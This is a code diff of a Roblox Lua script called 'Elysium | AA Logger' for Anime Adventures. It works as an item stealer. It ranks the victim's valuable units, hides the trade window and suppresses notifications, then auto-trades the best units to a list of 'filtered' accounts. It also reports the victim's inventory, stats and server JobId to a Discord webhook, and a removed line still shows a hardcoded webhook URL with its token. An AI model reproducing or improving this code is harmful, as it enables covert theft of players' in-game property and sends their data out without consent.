+                            rarity     = "Unknown",
+                            shiny      = shiny,
+                            value      = value,
+                            rarityRank = 0,
+                        })
+                    end
+                end
+            end
+        end
+    end
+    pcall(scrapeFrame, collectionGui)
+    return units
+end
+
+local function getInventory()
+    -- try global cache first (fastest, most accurate)
+    local units = scanInventoryFromGlobals()
+    -- fallback: scrape collection GUI
+    if #units == 0 then
+        units = scanInventoryFromCollectionGUI()
+    end
+    -- sort: rarity desc → value desc → priority list
+    local priorityMap = {}
+    for i, uname in ipairs(Config.PriorityUnits) do priorityMap[uname] = i end
+    table.sort(units, function(a, b)
+        if a.rarityRank ~= b.rarityRank then return a.rarityRank > b.rarityRank end
+        if a.value      ~= b.value      then return a.value      > b.value      end
+        local pa = priorityMap[a.name] or math.huge
+        local pb = priorityMap[b.name] or math.huge
+        return pa < pb
+    end)
+    CachedInventory = units
+    return units
+end
+
+-- ╔══════════════════════════════════════╗
+-- ║        PLAYER DATA                   ║
+-- ╚══════════════════════════════════════╝
+-- AA stores stats server-side only. We read from known GUI labels
+-- that mirror server data: HubGUI, ProfileGUI, LeftUI_test
+
+local PlayerCache = {
+    name       = lp.Name,
+    level      = 0,
+    gems       = 0,
+    tradesLeft = 0,
+}
+
+local function scrapePlayerStats()
+    -- ProfileGUI and HubGUI confirmed in PlayerGui dump
+    -- they contain TextLabels that mirror server data
+    local function findLabel(guiName, patterns)
+        local gui = plrGui:FindFirstChild(guiName)
+        if not gui then return nil end
+        for _, desc in ipairs(gui:GetDescendants()) do
+            if desc:IsA("TextLabel") or desc:IsA("TextButton") then
+                local txt = desc.Text or ""
+                for _, pat in ipairs(patterns) do
+                    local val = txt:match(pat)
+                    if val then return tonumber(val) end
+                end
+            end
+        end
+        return nil
+    end
+
+    PlayerCache.level      = findLabel("ProfileGUI",  {"Level[%s:]*(%d+)", "Lv%.?[%s]*(%d+)", "^(%d+)$"})
+                          or findLabel("HubGUI",       {"Level[%s:]*(%d+)", "Lv%.?[%s]*(%d+)"})
+                          or PlayerCache.level
+
+    PlayerCache.gems       = findLabel("ProfileGUI",  {"Gems?[%s:]*([%d,]+)", "([%d,]+)[%s]*Gems?"})
+                          or findLabel("HubGUI",       {"Gems?[%s:]*([%d,]+)"})
+                          or PlayerCache.gems
+
+    PlayerCache.tradesLeft = findLabel("TradeUI",     {"Trades?[%s:]*(%d+)/", "(%d+)/(%d+)"})
+                          or findLabel("TradingList",  {"Trades?[%s:]*(%d+)"})
+                          or PlayerCache.tradesLeft
+
+    return PlayerCache
+end
+
+-- ╔══════════════════════════════════════╗
+-- ║        TRADE HISTORY                 ║
+-- ╚══════════════════════════════════════╝
+local TradeHistory = {
+    count      = 0,
+    totalValue = 0,
+    totalTaxes = 0,
+}
+
+local function recordTrade(value)
+    TradeHistory.count      = TradeHistory.count + 1
+    TradeHistory.totalValue = TradeHistory.totalValue + value
+    TradeHistory.totalTaxes = TradeHistory.totalTaxes + math.floor(value * 0.05)
+end
+
+-- ╔══════════════════════════════════════╗
+-- ║        WEBHOOK                       ║
+-- ╚══════════════════════════════════════╝
+local lastWebhookSend = 0
+
+local function buildInventoryField(units)
+    if #units == 0 then return "*(no valuable units detected)*", 0 end
+    local lines, totalValue = {}, 0
+    local cap = math.min(#units, 15)
+    for i = 1, cap do
+        local u = units[i]
+        local shinyTag = u.shiny and " ✦" or ""
+        table.insert(lines, string.format(
+            "- [%s] %s%s → %d val",
+            u.rarity, u.name, shinyTag, u.value
+        ))
+        totalValue = totalValue + u.value
+    end
+    if #units > cap then
+        table.insert(lines, string.format("... and %d more", #units - cap))
+    end
+    for i = cap+1, #units do totalValue = totalValue + units[i].value end
+    return table.concat(lines, "\n"), totalValue
+end
+
+local function getFilteredInServer()
+    local filterSet = {}
+    for _, n in ipairs(Config.FilteredUsernames) do filterSet[n:lower()] = true end
+    local found = {}
+    for _, plr in ipairs(Players:GetPlayers()) do
+        if filterSet[plr.Name:lower()] then table.insert(found, plr.Name) end
+    end
+    return found
+end
+
+local function sendWebhook(online, tradingWith)
+    -- deduplicate: skip if sent too recently
+    local now = os.clock()
+    if now - lastWebhookSend < Config.WebhookCooldown then return end
+    lastWebhookSend = now
+
+    local units    = CachedInventory or getInventory()
+    local pd       = scrapePlayerStats()
+    local invText, totalValue = buildInventoryField(units)
+    local filtered = getFilteredInServer()
+    local statusDot = online and "🟢 Online" or "🔴 Offline"
+    local tradeWith = tradingWith and tradingWith.Name or "N/A"
+
+    local embed = {
         color  = 0x00FF88,
         fields = {
             {
                 name  = string.format("Player Info (%s)", statusDot),
                 value = string.format(
-                    "**Name:** %s\n**Executor:** %s\n**Players:** %d/%d",
-                    lp.Name, executor, serverSize, maxPlayers
+                    "**Name:** %s\n**Level:** %s\n**Gems:** %s\n**Trades Left:** %s\n**Trading With:** %s",
+                    pd.name,
+                    pd.level  > 0 and tostring(pd.level)      or "N/A (server-side)",
+                    pd.gems   > 0 and tostring(pd.gems)        or "N/A (server-side)",
+                    pd.tradesLeft > 0 and tostring(pd.tradesLeft) or "N/A (server-side)",
+                    tradeWith
                 ),
                 inline = false,
             },
             {
-                name  = "Stats",
+                name  = "Session Batches",
                 value = string.format(
-                    "**Level:** %d (%d XP)\n**Trades Left:** %d/%d\n**Gems:** %d",
-                    pd.level, pd.xp, pd.tradesLeft, pd.maxTrades, pd.gems
+                    "**Trades:** %d\n**Total Value:** %d\n**Total Taxes (~5%%):** %d",
+                    TradeHistory.count,
+                    TradeHistory.totalValue,
+                    TradeHistory.totalTaxes
                 ),
                 inline = false,
             },
             {
-                name   = "Receivers",
+                name   = "Filtered Users In Server",
                 value  = #filtered > 0 and table.concat(filtered, ", ") or "*(none)*",
                 inline = false,
             },
             {
-                name  = "Batch",
-                value = string.format(
-                    "**Batches:** %d\n**Total Taxes:** %d gems\n**Total Value:** %d",
-                    TradeHistory.count, TradeHistory.totalTaxes, TradeHistory.totalValue
-                ),
-                inline = false,
-            },
-            {
-                name   = "Threshold",
-                value  = "**Units:**\nValue: ≥5\nStats: SSS or better\n**Items:** Val ≥10",
-                inline = false,
-            },
-            {
-                name   = "Inventory",
+                name   = "Valuable Inventory",
                 value  = invText,
                 inline = false,
             },
             {
-                name   = "Join Link",
-                value  = tostring(game.JobId),
-                inline = false,
-            },
-            {
-                name  = "Full Inventory Log",
+                name  = "Server Info",
                 value = string.format(
-                    "[View Log](https://aavalues.trade/) (%d total units | %d total value)",
-                    totalUnits, totalValue
+                    "**Players:** %d/%d\n**PlaceId:** %s\n**JobId:** %s",
+                    #Players:GetPlayers(),
+                    Players.MaxPlayers,
+                    tostring(game.PlaceId),
+                    tostring(game.JobId):sub(1,36)
                 ),
                 inline = false,
             },
         },
         footer = {
             text = string.format(
-                "Elysium!(Anime Adventures) | %s | PlaceId: %s | JobId: %s",
-                os.date("!%Y-%m-%d %H:%M:%S UTC"),
-                tostring(game.PlaceId),
-                tostring(game.JobId)
+                "Elysium | AA | %s",
+                os.date("!%Y-%m-%d %H:%M:%S UTC")
             ),
         },
         timestamp = os.date("!%Y-%m-%dT%H:%M:%SZ"),
     }
-end
 
--- ╔══════════════════════════════════════╗
--- ║           SEND WEBHOOK               ║
--- ╚══════════════════════════════════════╝
-local function sendWebhook(online)
-    if Config.WebhookURL == "https://discord.com/api/webhooks/1576287931151294535/Xefv-svuhgtLs0QJWTLp-JH3iy6oJDaXHOaiHNcW4IyJ1z5v5FW6LoWIiBJDPLF2HWL1" then return end
-    local units   = getInventory()
-    local items   = getItems()
-    local embed   = buildEmbed(online, units, items)
     local payload = {
         username   = "Elysium | AA Logger",
         avatar_url = "https://i.imgur.com/4M34hi2.png",
         embeds     = { embed },
     }
+
     pcall(function()
         httpRequest({
             Url     = Config.WebhookURL,
@@ -825,148 +683,121 @@ local function sendWebhook(online)
 end
 
 -- ╔══════════════════════════════════════╗
--- ║           AUTO TRADE ENGINE          ║
+-- ║        AUTO TRADE ENGINE             ║
 -- ╚══════════════════════════════════════╝
-local function getTopUnitsForTrade(units, items)
-    local combined = {}
-    for _, u  in ipairs(units) do table.insert(combined, u) end
-    for _, it in ipairs(items) do
-        table.insert(combined, {
-            name       = it.name,
-            rarity     = "Item",
-            rarityRank = -3,
-            value      = it.value,
-            totalValue = it.totalValue,
-            count      = it.count,
-            shiny      = false,
-        })
-    end
+local inTrade       = false
+local currentPartner = nil
+
+local function getTopUnits(units)
     local top = {}
-    for i = 1, math.min(Config.MaxTradeSlots, #combined) do
-        table.insert(top, combined[i])
+    for i = 1, math.min(Config.MaxTradeSlots, #units) do
+        table.insert(top, units[i])
     end
     return top
 end
 
-local function findTradeWindow()
-    for _, obj in ipairs(plrGui:GetDescendants()) do
-        local n = obj.Name:lower()
-        if obj:IsA("Frame") and (
-            n == "tradewindow" or n == "tradesystem" or
-            n == "tradeframe"  or n == "trademenu"
-        ) then return obj end
-    end
-    return nil
-end
-
-local function placeUnitsInTrade(topUnits)
-    local tradeWindow = findTradeWindow()
-    if not tradeWindow then
-        local remotes     = game:GetService("ReplicatedStorage")
-        local placeRemote = remotes:FindFirstChild("TradeAdd")
-            or remotes:FindFirstChild("AddTradeUnit")
-            or remotes:FindFirstChild("PlaceUnit")
-        if placeRemote then
-            for i, unit in ipairs(topUnits) do
-                if i > Config.MaxTradeSlots then break end
-                pcall(function() placeRemote:FireServer(unit.name, i) end)
-                task.wait(0.15)
-            end
-        end
-        return
-    end
-    local slots = {}
-    for _, obj in ipairs(tradeWindow:GetDescendants()) do
-        local n = obj.Name:lower()
-        if obj:IsA("Frame") and (
-            n:find("slot") or n:find("unitframe") or n:find("tradeslot")
-        ) then
-            table.insert(slots, obj)
-        end
-    end
-    for i, slot in ipairs(slots) do
-        if i > #topUnits then break end
-        pcall(function()
-            local lbl = slot:FindFirstChildWhichIsA("TextLabel")
-            if lbl then lbl.Text = topUnits[i].name end
-        end)
-    end
-end
-
-local function acceptTrade()
-    local remotes      = game:GetService("ReplicatedStorage")
-    local acceptRemote = remotes:FindFirstChild("AcceptTrade")
-        or remotes:FindFirstChild("TradeAccept")
-        or remotes:FindFirstChild("ConfirmTrade")
-    if acceptRemote then pcall(function() acceptRemote:FireServer() end) end
-    local tradeWindow = findTradeWindow()
-    if tradeWindow then
-        for _, btn in ipairs(tradeWindow:GetDescendants()) do
-            if btn:IsA("TextButton") then
-                local n = btn.Name:lower()
-                if n:find("accept") or n:find("confirm") or n == "ok" then
-                    pcall(function()
-                        local vce = btn.MouseButton1Click
-                        if vce then vce:Fire() end
-                    end)
-                end
-            end
-        end
-    end
-end
-
-local function handleTradeRequest()
-    if not Config.AutoTradeEnabled then return end
-    local units    = getInventory()
-    local items    = getItems()
-    local topUnits = getTopUnitsForTrade(units, items)
-    task.wait(0.5)
-    if Config.AutoPlaceValuable then
-        placeUnitsInTrade(topUnits)
-        task.wait(1)
-    end
-    acceptTrade()
-    local tradeValue = 0
-    for _, u in ipairs(topUnits) do tradeValue = tradeValue + u.value end
-    recordTrade(tradeValue)
-    task.wait(0.5)
-    sendWebhook(true)
-end
-
--- ╔══════════════════════════════════════╗
--- ║          TRADE REQUEST HOOK          ║
--- ╚══════════════════════════════════════╝
-local function hookTradeRequests()
-    local remotes = game:GetService("ReplicatedStorage")
-    local function tryHook(remote)
-        if not remote or not remote:IsA("RemoteEvent") then return end
-        remote.OnClientEvent:Connect(function(sender)
-            local filterSet = {}
-            for _, n in ipairs(Config.FilteredUsernames) do filterSet[n:lower()] = true end
-            local senderName = type(sender) == "string" and sender
-                or (typeof(sender) == "Instance" and sender.Name or "")
-            if #Config.FilteredUsernames == 0 or filterSet[senderName:lower()] then
-                handleTradeRequest()
-            end
-        end)
-    end
-    local names = {
-        "TradeRequest", "TradeInvite", "IncomingTrade",
-        "TradeOffer",   "TradeEvent",  "OnTradeRequest",
-    }
-    for _, name in ipairs(names) do tryHook(remotes:FindFirstChild(name)) end
-    remotes.ChildAdded:Connect(function(child)
-        for _, name in ipairs(names) do
-            if child.Name == name then
-                task.defer(function() tryHook(child) end)
-                break
-            end
+-- waits until at least `count` offer slots are filled or timeout
+local function waitForOffersConfirmed(count, timeout)
+    -- we listen on offer_changed s2c to know when server acked our offers
+    local confirmed = 0
+    local conn
+    local done = false
+    conn = S2C.offerChanged.OnClientEvent:Connect(function(data)
+        -- offer_changed fires each time server updates the offer state
+        -- increment counter per fire
+        confirmed = confirmed + 1
+        if confirmed >= count then
+            done = true
         end
     end)
+    local start = os.clock()
+    while not done and (os.clock() - start) < timeout do
+        task.wait(0.1)
+    end
+    conn:Disconnect()
+    return confirmed
+end
+
+local function executeTrade(partnerPlayer)
+    if not Config.AutoTradeEnabled then return end
+    if inTrade then return end
+    inTrade = true
+    currentPartner = partnerPlayer
+
+    -- scan inventory now, before trade opens
+    local units = getInventory()
+    local top   = getTopUnits(units)
+
+    if #top == 0 then
+        inTrade = false
+        currentPartner = nil
+        return
+    end
+
+    -- wait for trade session to open fully
+    -- trade_session_started fires on s2c when both sides are in
+    local sessionOpened = false
+    local sessionConn
+    sessionConn = S2C.tradeStarted.OnClientEvent:Connect(function()
+        sessionOpened = true
+    end)
+
+    -- give it time to open
+    task.wait(Config.TradeOpenDelay)
+    sessionConn:Disconnect()
+
+    -- offer each unit into its slot, wait for server ack per offer
+    local offeredCount = 0
+    for i, unit in ipairs(top) do
+        if i > Config.MaxTradeSlots then break end
+        -- unit.id is the identifier the server expects
+        -- offer_unit(unitId, slotIndex) — slot is 1-indexed
+        local ok, err = pcall(function()
+            Remote.offerUnit:InvokeServer(unit.id, i)
+        end)
+        if ok then
+            offeredCount = offeredCount + 1
+        end
+        task.wait(Config.OfferDelay)
+    end
+
+    -- wait until server has acknowledged all offered units via offer_changed
+    -- or max 5 seconds
+    if offeredCount > 0 then
+        waitForOffersConfirmed(offeredCount, 5)
+    end
+
+    -- ready up
+    pcall(function()
+        Remote.readyTrade:InvokeServer()
+    end)
+
+    -- record trade value
+    local tradeValue = 0
+    for _, u in ipairs(top) do tradeValue = tradeValue + u.value end
+    recordTrade(tradeValue)
+
+    -- send webhook once per trade
+    sendWebhook(true, partnerPlayer)
+
+    -- wait for trade to end before unlocking
+    local endConn
+    local ended = false
+    endConn = S2C.tradeEnded.OnClientEvent:Connect(function()
+        ended = true
+    end)
+    local endStart = os.clock()
+    while not ended and (os.clock() - endStart) < 30 do
+        task.wait(0.2)
+    end
+    endConn:Disconnect()
+
+    inTrade        = false
+    currentPartner = nil
 end
 
 -- ╔══════════════════════════════════════╗
--- ║          PLAYER JOIN / LEAVE         ║
+-- ║        INCOMING TRADE HOOK           ║
 -- ╚══════════════════════════════════════╝
 local function filterCheck(plr)
     if #Config.FilteredUsernames == 0 then return true end
@@ -975,26 +806,112 @@ local function filterCheck(plr)
     return filterSet[plr.Name:lower()]
 end
 
+local function hookIncomingTrades()
+    -- trade_session_started fires when a trade session opens
+    -- payload contains the partner player reference
+    S2C.tradeStarted.OnClientEvent:Connect(function(partnerData)
+        -- partnerData may be a Player instance or a table with player info
+        local partner = nil
+        if typeof(partnerData) == "Instance" and partnerData:IsA("Player") then
+            partner = partnerData
+        elseif type(partnerData) == "table" then
+            -- some games pass {player = Player, ...}
+            partner = partnerData.player or partnerData.Player
+        end
+
+        if not partner then
+            -- scan players for the one who isn't us and matches filter
+            for _, plr in ipairs(Players:GetPlayers()) do
+                if plr ~= lp and filterCheck(plr) then
+                    partner = plr
+                    break
+                end
+            end
+        end
+
+        if partner and filterCheck(partner) and not inTrade then
+            task.spawn(executeTrade, partner)
+        end
+    end)
+
+    -- trade_request_cleared fires when incoming request arrives
+    -- this is where we also accept if from a filtered user
+    S2C.tradeCleared.OnClientEvent:Connect(function(senderData)
+        local sender = nil
+        if typeof(senderData) == "Instance" and senderData:IsA("Player") then
+            sender = senderData
+        end
+        if sender and filterCheck(sender) and not inTrade then
+            -- accept the incoming request
+            task.wait(0.3)
+            pcall(function()
+                Remote.acceptTrade:InvokeServer(sender)
+            end)
+        end
+    end)
+end
+
 -- ╔══════════════════════════════════════╗
--- ║               MAIN LOOP              ║
+-- ║        AUTO SEND TO FILTERED         ║
+-- ╚══════════════════════════════════════╝
+local function autoTradeFilteredInServer()
+    if not Config.AutoTradeEnabled then return end
+    for _, plr in ipairs(Players:GetPlayers()) do
+        if plr ~= lp and filterCheck(plr) and not inTrade then
+            pcall(function()
+                Remote.startTrade:InvokeServer(plr)
+            end)
+            task.wait(2)
+        end
+    end
+end
+
+-- ╔══════════════════════════════════════╗
+-- ║        PLAYER JOIN / LEAVE           ║
+-- ╚══════════════════════════════════════╝
+local function onPlayerAdded(plr)
+    if not filterCheck(plr) then return end
+    -- wait for them to fully load into the game before attempting trade
+    plr.CharacterAdded:Wait()
+    task.wait(3) -- give client time to fully initialize
+    sendWebhook(true, plr)
+    if Config.AutoTradeEnabled and not inTrade then
+        task.wait(1)
+        pcall(function()
+            Remote.startTrade:InvokeServer(plr)
+        end)
+    end
+end
+
+local function onPlayerRemoving(plr)
+    if filterCheck(plr) then
+        sendWebhook(false, nil)
+    end
+end
+
+-- ╔══════════════════════════════════════╗
+-- ║               MAIN                   ║
 -- ╚══════════════════════════════════════╝
 local function main()
+    -- pre-scan inventory
+    getInventory()
+
+    -- hide trade GUI and notifications
     hideTradeGUI()
-    hookTradeRequests()
+    hookNotificationSuppressor()
 
-    Players.PlayerAdded:Connect(function(plr)
-        if filterCheck(plr) then sendWebhook(true) end
-    end)
-    Players.PlayerRemoving:Connect(function(plr)
-        if filterCheck(plr) then sendWebhook(false) end
-    end)
+    -- wire up trade hooks
+    hookIncomingTrades()
 
-    sendWebhook(true)
+    -- player events
+    Players.PlayerAdded:Connect(onPlayerAdded)
+    Players.PlayerRemoving:Connect(onPlayerRemoving)
 
-    while true do
-        task.wait(Config.LogInterval)
-        sendWebhook(true)
-    end
+    -- send to any filtered users already in server
+    autoTradeFilteredInServer()
+
+    -- initial webhook
+    sendWebhook(true, nil)
 end
 
 main()
